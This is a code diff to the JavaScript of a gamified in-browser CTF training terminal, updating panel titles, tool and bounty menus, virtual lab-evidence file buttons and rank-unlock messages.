+        printLine('  flag <ans> / hint  — Submit solution for XP & Rank elevation, or request a hint', 'ok');
         if (isVisitor) {
-          printLine('  vdisplay / cctv / anon / browser / leak / world / logout — Sector Mirage modules', 'ok');
+          printLine('  world / vdisplay / cctv / anon / browser / leak / logout — Unlocked modules', 'ok');
         }
         printLine('  nav / status / clear / exit — Public GPS Navigator, terminal stats, or close deck', 'dim');
         return;
@@ -11010,12 +11268,12 @@
     const ctfDockToggleBtns = [];
     const ctfMiniTerms = [];
     const ctfPanelDefs = [
-      { slot: 1, key: 'TTY1', title: `TTY1 // ${CTF_QUEST_CHAIN.length}-QUEST CTF LADDER`, tag: 'RANK 0 → RANK 9', tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty1Body, sweep: false },
-      { slot: 2, key: 'TTY2', title: 'TTY2 // TIER HOP & 14 CLI TOOLS', tag: 'CLICK TO EXEC', tagCls: '', body: ctfTty2Body, sweep: false },
-      { slot: 3, key: 'TTY3', title: 'TTY3 // LIVE LABYRINTH SENSOR', tag: 'LIVE STREAM', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty3Body, sweep: true },
-      { slot: 4, key: 'TTY4', title: 'TTY4 // SANDBOX EVIDENCE LAB', tag: 'CLICK TO INSPECT', tagCls: 'cmd-ctf-mini-term__tag--warn', body: ctfTty4Body, sweep: false },
-      { slot: 5, key: 'TTY5', title: 'TTY5 // ACTIVE QUEST & CLI LAB', tag: `${CTF_TOTAL_XP_POOL.toLocaleString()} XP POOL`, tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty5Body, sweep: true },
-      { slot: 6, key: 'TTY6', title: 'TTY6 // 10-RANK CAREER PATH', tag: 'UPSKILL', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty6Body, sweep: false }
+      { slot: 1, key: 'TTY1', title: 'TTY1 // CTF LADDER', tag: 'R0 → R9', tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty1Body, sweep: false },
+      { slot: 2, key: 'TTY2', title: 'TTY2 // ARENA & 21 TOOLS', tag: 'CLICK EXEC', tagCls: '', body: ctfTty2Body, sweep: false },
+      { slot: 3, key: 'TTY3', title: 'TTY3 // LIVE SENSOR', tag: 'LIVE', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty3Body, sweep: true },
+      { slot: 4, key: 'TTY4', title: 'TTY4 // LAB EVIDENCE', tag: '14 FILES', tagCls: 'cmd-ctf-mini-term__tag--warn', body: ctfTty4Body, sweep: false },
+      { slot: 5, key: 'TTY5', title: 'TTY5 // ACTIVE OPS', tag: `${CTF_TOTAL_XP_POOL.toLocaleString()} XP`, tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty5Body, sweep: true },
+      { slot: 6, key: 'TTY6', title: 'TTY6 // WORLD & RANKS', tag: 'UNLOCK', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty6Body, sweep: false }
     ];
 
     function syncDockButtonStates() {
@@ -11089,7 +11347,7 @@
 
       const children = [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: pdef.title }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__title', text: pdef.title, title: pdef.title }),
           SEC.el('div', { className: 'cmd-ctf-mini-term__right' }, [
             SEC.el('span', { className: `cmd-ctf-mini-term__tag${pdef.tagCls ? ` ${pdef.tagCls}` : ''}`, text: pdef.tag }),
             collapseBtn,
@@ -11499,26 +11757,24 @@
         [`[${ctfQuestState.rank >= 2 ? '►' : '#'}] NORMAL (${tcBoot.normal}/${ttBoot.normal}) +200XP [RANK 2+]`, ctfQuestState.rank >= 2 ? 'sys' : 'dim'],
         [`[${ctfQuestState.rank >= 4 ? '►' : '#'}] HARD   (${tcBoot.hard}/${ttBoot.hard}) +350XP [RANK 4+]`, ctfQuestState.rank >= 4 ? 'sys' : 'dim'],
         [`[${ctfQuestState.rank >= 6 ? '►' : '#'}] ELITE  (${tcBoot.elite}/${ttBoot.elite}) +500XP [RANK 6+]`, ctfQuestState.rank >= 6 ? 'warn' : 'dim'],
-        [`> ACTIVE: ${curBoot ? `${curBoot.id} — ${curBoot.title.slice(0, 28)}` : 'READY'}`, 'warn']
+        [`> ACTIVE: ${curBoot ? `${curBoot.id} — ${curBoot.title.slice(0, 26)}` : 'READY'}`, 'warn']
       ];
-      streamMiniTerm(ctfTty1Body, tty1Lines, 140, 85);
+      streamMiniTerm(ctfTty1Body, tty1Lines, 140, 65, () => { ctfTty1Body.scrollTop = 0; });
 
-      // TTY2: Interactive Tier Hop & 14-Tool CTF Playbook
+      // TTY2: Interactive Tier Hop, Virtual Cyber-Range Boxes, Bounties & 21-Tool Playbook
       streamMiniTerm(ctfTty2Body, [
-        [`fs-os@tty2:~$ hop --menu // ${CTF_QUEST_CHAIN.length} CTF TASKS`, 'cmd'],
-        [`  quests [easy|normal|hard|elite] | hop <1-${CTF_QUEST_CHAIN.length}>`, 'ok'],
-        ['  b64dec | hex2txt | xor | rot13 | caesar | rev', 'sys'],
-        ['  jwtdec | atbash | bin2txt | cidr | chmod | hash', 'sys']
-      ], 290, 85, () => {
+        [`fs-os@tty2:~$ arena --menu // ${CTF_QUEST_CHAIN.length} TASKS`, 'cmd'],
+        ['  boxes | scan <box> | bounties | cvss <vec>', 'ok'],
+        ['  world-preview | profile | tools | hop next', 'sys']
+      ], 260, 65, () => {
         const chipRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
           [`${CTF_QUEST_CHAIN.length} QUESTS`, 'quests', true],
-          ['HOP NEXT', 'hop next', true],
-          ['EASY', 'quests easy', false],
-          ['NORMAL', 'quests normal', false],
-          ['HARD', 'quests hard', false],
-          ['ELITE', 'quests elite', false],
-          ['TRACKS', 'tracks', false],
-          ['14 TOOLS', 'tools', false],
+          ['5 LAB BOXES', 'boxes', true],
+          ['15 BOUNTIES', 'bounties', false],
+          ['WORLD TEASER', 'world-preview', true],
+          ['HOP NEXT', 'hop next', false],
+          ['21 TOOLS', 'tools', false],
+          ['PROFILE', 'profile', false],
           ['RANK', 'rank', false]
         ].map(([lbl, cmdStr, isPrimary]) => SEC.el('button', {
           type: 'button',
@@ -11527,23 +11783,22 @@
           onClick: () => runFromHudChip(cmdStr)
         })));
         ctfTty2Body.appendChild(chipRow);
-        ctfTty2Body.scrollTop = ctfTty2Body.scrollHeight;
+        ctfTty2Body.scrollTop = 0;
       });
 
       // TTY3: Live Continuous In-World Labyrinth Sensor (ZERO internal/backend/admin mentions!)
       streamMiniTerm(ctfTty3Body, [
-        ['fs-os@tty3:~$ tail -f /var/log/labyrinth/sensor.log', 'cmd'],
-        [`[INIT] Sandboxed CTF Arena armed :: ${CTF_QUEST_CHAIN.length} Quests + 14 Tools`, 'ok'],
-        ['[IDS]  Behavioral probe analyzer ACTIVE (Zero-Trust Mode)', 'sys'],
-        ['[SEAL] 10 Career Ranks (0 -> 9) & 4 Difficulty Tiers live', 'warn'],
-        ['[LIVE] Monitoring TTY0 commands & quest telemetry...', 'crit']
-      ], 430, 95);
+        ['fs-os@tty3:~$ tail -f /var/log/arena/sensor.log', 'cmd'],
+        [`[INIT] BIG ARENA armed :: ${CTF_QUEST_CHAIN.length} Quests + 5 Boxes + 21 Tools`, 'ok'],
+        ['[IDS]  Behavioral telemetry ACTIVE (Zero-Trust Mode)', 'sys'],
+        ['[SEAL] 10 Career Ranks -> Unlock FULL WORLD at R9!', 'warn']
+      ], 390, 75);
 
       const ambientRadarLines = [
         ['[CRYPTO] Verifying AES-256-GCM sandbox veil ......... [ OK ]', 'dim'],
-        ['[SHIELD] Static client sandbox • CSP script-src self locked', 'ok'],
-        [`[QUESTS] ${CTF_QUEST_CHAIN.length} real-world CTF quests armed • ${CTF_TOTAL_XP_POOL.toLocaleString()} XP pool`, 'sys'],
-        ['[MIRAGE] Decoy shadow layer armed against traversal probes', 'warn'],
+        ['[RANGE]  5 Virtual Cyber-Range Machines online ("boxes")', 'ok'],
+        [`[ARENA]  ${CTF_QUEST_CHAIN.length} quests + 15 Bounty Triage cases (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)`, 'sys'],
+        ['[WORLD]  Real-time global attacks globe waiting at Rank 9!', 'warn'],
         ['[WATCH]  Awaiting next challenger command on TTY0...', 'dim']
       ];
       ctfRadarInterval = setInterval(() => {
@@ -11553,21 +11808,22 @@
         appendMiniLine(ctfTty3Body, msg, cls, true);
       }, 3200);
 
-      // TTY4: Interactive Sandbox Evidence Filesystem Lab (Click to inspect & solve quests!)
+      // TTY4: Interactive Sandbox Evidence Filesystem Lab (14 Clickable Files!)
       streamMiniTerm(ctfTty4Body, [
-        ['fs-os@tty4:~$ ls -la /labyrinth/evidence/', 'cmd'],
-        ['> Click any virtual evidence file below to inspect clues:', 'ok'],
-        ['> Decode with hex2txt, b64dec, cidr, chmod, jwtdec, xor, atbash!', 'dim']
-      ], 570, 95, () => {
+        ['fs-os@tty4:~$ ls /lab/evidence/ (14 files)', 'cmd'],
+        ['> Click any virtual lab artifact to inspect:', 'ok']
+      ], 510, 70, () => {
         const probeRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
           ['briefing.txt', 'cat briefing.txt'],
           ['signal_01.hex', 'cat signal_01.hex'],
           ['waf_alert.log', 'cat waf_alert.log'],
           ['crontab.bak', 'cat crontab.bak'],
-          ['auth_jwt.tok', 'cat auth_jwt.tok'],
-          ['apex_shard.enc', 'cat apex_shard.enc'],
-          ['dns_zone.txt', 'cat dns_zone.txt'],
-          ['firewall.rules', 'cat firewall.rules']
+          ['lab_vault_env.bak', 'cat lab_vault_env.bak'],
+          ['lab_api_swagger.json', 'cat lab_api_swagger.json'],
+          ['lab_api_trace.http', 'cat lab_api_trace.http'],
+          ['lab_cloud_iam.json', 'cat lab_cloud_iam.json'],
+          ['lab_k8s_pod.yaml', 'cat lab_k8s_pod.yaml'],
+          ['lab_soc_edr.log', 'cat lab_soc_edr.log']
         ].map(([lbl, cmdStr]) => SEC.el('button', {
           type: 'button',
           className: 'cmd-ctf-chip-btn',
@@ -11575,54 +11831,54 @@
           onClick: () => runFromHudChip(cmdStr)
         })));
         ctfTty4Body.appendChild(probeRow);
-        ctfTty4Body.scrollTop = ctfTty4Body.scrollHeight;
+        ctfTty4Body.scrollTop = 0;
       });
 
-      // TTY5: Live Cycling Active Quest & Toolkit Usage Dossier
+      // TTY5: Live Cycling Active Quest, Cyber-Range & Toolkit Dossier
       const dossierFrames = [
         () => {
           const activeQ = getActiveQuest();
           return [
-            ['fs-os@tty5:~$ watch -n 4 labyr --active-quest', 'cmd'],
+            ['fs-os@tty5:~$ watch -n 4 arena --active', 'cmd'],
             [`ACTIVE : ${activeQ ? `${activeQ.id} [${activeQ.tierLabel}] +${activeQ.xp}XP` : 'CTF-001'}`, 'ok'],
-            [`DOMAIN : ${activeQ?.domain || 'SOC & Crypto'} — ${activeQ?.title?.slice(0, 26) || ''}`, 'sys'],
+            [`DOMAIN : ${activeQ?.domain || 'SOC & Crypto'} — ${activeQ?.title?.slice(0, 24) || ''}`, 'sys'],
             [`SCORE  : ${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} Solved • ${ctfQuestState.xp}/${CTF_TOTAL_XP_POOL} XP`, 'warn'],
-            [`CMD    : Type "quest" to read task, "flag <ans>" or "hop <1-${CTF_QUEST_CHAIN.length}>"!`, 'dim']
+            [`CMD    : "quest", "flag <ans>", "hop <1-${CTF_QUEST_CHAIN.length}>", "boxes"`, 'dim']
           ];
         },
         () => [
-          ['fs-os@tty5:~$ labyr --examples crypto', 'cmd'],
-          ['$ hex2txt 55 45 68 42  -> Unwrap hex bytes to ASCII', 'sys'],
-          ['$ b64dec Q1lCRVI=      -> Decode Base64 strings', 'sys'],
-          ['$ xor 0x2A 79 62 6b    -> Decrypt XOR keystream', 'ok'],
-          ['$ jwtdec <token>       -> Inspect JWT JSON payload', 'dim']
+          ['fs-os@tty5:~$ arena --cyber-range', 'cmd'],
+          ['$ boxes                 -> List 5 Virtual Lab Machines', 'ok'],
+          ['$ scan lab-vault-01     -> Enumerate ports & leaks', 'sys'],
+          ['$ bounties              -> 15 Bug-Bounty Triage Cases', 'sys'],
+          ['$ cvss AV:N/AC:L/...    -> Exact CVSS v3.1 Base Score', 'warn']
         ],
         () => [
-          ['fs-os@tty5:~$ labyr --examples net-dfir', 'cmd'],
+          ['fs-os@tty5:~$ arena --decoders', 'cmd'],
+          ['$ hex2txt / b64dec      -> Unwrap Hex & Base64 layers', 'sys'],
+          ['$ xor 0x3C <hex>        -> Decrypt XOR keystream', 'ok'],
           ['$ cidr 192.168.40.64/26 -> Compute subnet & broadcast', 'sys'],
-          ['$ chmod 4755            -> Decode SUID/SGID/Sticky bits', 'sys'],
-          ['$ rev <txt> | atbash    -> Chain mirror & reverse ciphers', 'ok'],
-          ['$ hash <text>           -> Generate live SHA-256 digest', 'warn']
+          ['$ chmod 4755 / jwtdec   -> Audit SUID & JWT tokens', 'warn']
         ]
       ];
-      streamMiniTerm(ctfTty5Body, dossierFrames[0](), 710, 95);
+      streamMiniTerm(ctfTty5Body, dossierFrames[0](), 630, 75, () => { ctfTty5Body.scrollTop = 0; });
       ctfDossierInterval = setInterval(() => {
         if (!overlay.classList.contains('is-open') || ctfHudStageEl.classList.contains('is-hidden') || document.hidden) return;
         ctfDossierIdx = (ctfDossierIdx + 1) % dossierFrames.length;
         ctfTty5Body.textContent = '';
         dossierFrames[ctfDossierIdx]().forEach(([t, c], i, arr) => appendMiniLine(ctfTty5Body, t, c, i === arr.length - 1));
-      }, 4200);
+        ctfTty5Body.scrollTop = 0;
+      }, 4500);
 
-      // TTY6: 10-Rank Career Upskill Progression Roadmap (Strict Tier Completion — ZERO admin/backend hints!)
+      // TTY6: WORLD Teaser & 10-Rank Career Unlock Roadmap
       streamMiniTerm(ctfTty6Body, [
-        ['fs-os@tty6:~$ cat /labyrinth/.career_roadmap', 'cmd'],
-        [`[R0->R2] Finish ALL ${ttBoot.easy}/${ttBoot.easy} EASY   -> Unlock NORMAL (${ttBoot.normal})`, 'sys'],
-        ['[RANK 3] Halfway thru NORMAL      -> Unlock SECTOR MIRAGE', 'ok'],
-        [`[RANK 4] Finish ALL ${ttBoot.normal}/${ttBoot.normal} NORMAL -> Unlock HARD (${ttBoot.hard})`, 'sys'],
-        [`[RANK 6] Finish ALL ${ttBoot.hard}/${ttBoot.hard} HARD   -> Unlock ELITE (${ttBoot.elite})`, 'warn'],
-        [`[RANK 9] Finish ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} -> CISO GRANDMASTER (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)`, 'crit'],
-        ['> Master servers, DBs, accounts & blue-team defense!', 'ok']
-      ], 850, 95);
+        ['fs-os@tty6:~$ cat /arena/.world_unlock', 'cmd'],
+        [`[R0->R2] ALL ${ttBoot.easy}/${ttBoot.easy} EASY   -> NORMAL (${ttBoot.normal}) + lab-api-02`, 'sys'],
+        ['[RANK 3] Sector Mirage -> V-Display + WORLD Preview', 'ok'],
+        [`[R4->R6] ALL NORMAL/HARD -> ELITE (${ttBoot.elite}) + lab-soc-05`, 'warn'],
+        [`[RANK 9] CONQUER ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} -> FULL WORLD UNLOCKED!`, 'crit'],
+        ['> WORLD: Real Live Cyber Attacks, Attacked Sites, Ransomware & 3D OSINT!', 'ok']
+      ], 750, 70, () => { ctfTty6Body.scrollTop = 0; });
     }
 
     function syncCtfMultiHudVisibility() {
@@ -11641,7 +11897,7 @@
     overlay.addEventListener('click', (e) => {
       if (e.target === overlay) closeOverlay(overlay);
     });
-    overlay._printChallenge = printActiveCtfChallenge;
+    overlay._printChallenge = () => printSingleQuestBrief(getActiveQuest());
     overlay._playBoot = playBootBanner;
     overlay._printNotice = (msg, kind) => printLine(msg, kind || 'warn');
     overlay._onClose = () => {
@@ -11803,7 +12059,7 @@
     }
     if (opts && opts.reason === 'world-gate' && !isWorldViewerAuthorized() && typeof overlay._printNotice === 'function') {
       setTimeout(() => {
-        overlay._printNotice('[FS-SHIELD // CTF LABYRINTH] WORLD & V-DISPLAY are sealed behind Rank 3. Type "quests", "ls", or "challenge" to elevate your rank through real cybersecurity skill.', 'warn');
+        overlay._printNotice('[🌍 WORLD INTEL GATE] WORLD holds Real-Time Global Cyber Attacks, Live Attacked Websites, Ransomware Trackers, Passive OSINT & 3D Earth Telemetry — Type "world-preview" to explore what awaits, reach Rank 3 for Preview, or conquer ALL 150 Big Arena Quests (Rank 9) for FULL UNRESTRICTED WORLD!', 'warn');
         if (typeof overlay._printChallenge === 'function') overlay._printChallenge();
       }, 480);
     }
@@ -12076,6 +12332,7 @@
     playHudSfx,
     getTerminalRole,
     isTerminalAuthorized,
+    isFullWorldAuthorized,
     isWorldViewerAuthorized
   });
 })(window);
